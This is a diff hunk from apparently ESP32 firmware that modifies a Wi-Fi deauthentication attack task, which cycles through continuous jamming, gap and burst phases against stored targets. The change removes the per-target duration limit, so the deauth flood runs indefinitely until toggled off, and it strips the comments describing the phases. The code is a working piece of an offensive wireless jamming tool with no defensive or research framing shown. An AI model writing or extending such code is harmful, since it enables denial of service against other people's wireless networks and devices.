@@ -3752,24 +3752,22 @@ static void deauth_normal_task(void *arg) {
     if (!s_deauth_targets[idx].active) { vTaskDelete(NULL); return; }
     uint8_t frame[26];
     int64_t start_ms = esp_timer_get_time() / 1000;
-    int64_t end_ms = start_ms + (int64_t)s_deauth_targets[idx].duration_s * 1000;
     int state = 0;  /* 0=continuous jam, 1=gap, 2=burst */
     int64_t state_until = start_ms + 60000;  /* first 60s continuous jam */
 
     while (s_deauth_attack_on && s_deauth_targets[idx].active) {
         int64_t now_ms = esp_timer_get_time() / 1000;
-        if (now_ms >= end_ms) break;
 
         if (now_ms >= state_until) {
             if (state == 0) {
                 state = 1;
-                state_until = now_ms + 10000;  /* 10s gap */
+                state_until = now_ms + 10000;
             } else if (state == 1) {
                 state = 2;
-                state_until = now_ms + 10000;  /* 10s burst */
+                state_until = now_ms + 10000;
             } else {
                 state = 1;
-                state_until = now_ms + 10000;  /* 10s gap */
+                state_until = now_ms + 10000;
             }
         }
 
